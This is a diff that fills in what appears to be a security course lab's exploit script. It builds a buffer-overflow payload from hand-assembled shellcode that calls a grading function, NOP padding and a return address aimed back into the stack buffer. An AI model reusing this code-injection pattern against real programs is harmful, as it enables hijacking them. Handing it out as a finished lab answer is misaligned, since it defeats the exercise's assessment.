@@ -4,7 +4,21 @@
 TODO: replace the empty payload with the bytes required by the lab.
 """
 import sys
+import struct
+import os
 
-payload = b""
+BUF = 0x721000800fd0
+OFFSET = 24
+GRADE = 0x401a87
 
-sys.stdout.buffer.write(payload)
+shellcode = bytes.fromhex(
+    "bf04000000" +
+    "48b8" + struct.pack("<Q", GRADE).hex() +
+    "ffd0"
+)
+
+payload = shellcode
+payload += b"\x90" * (OFFSET - len(shellcode))
+payload += struct.pack("<Q", BUF)
+
+os.write(1, payload)
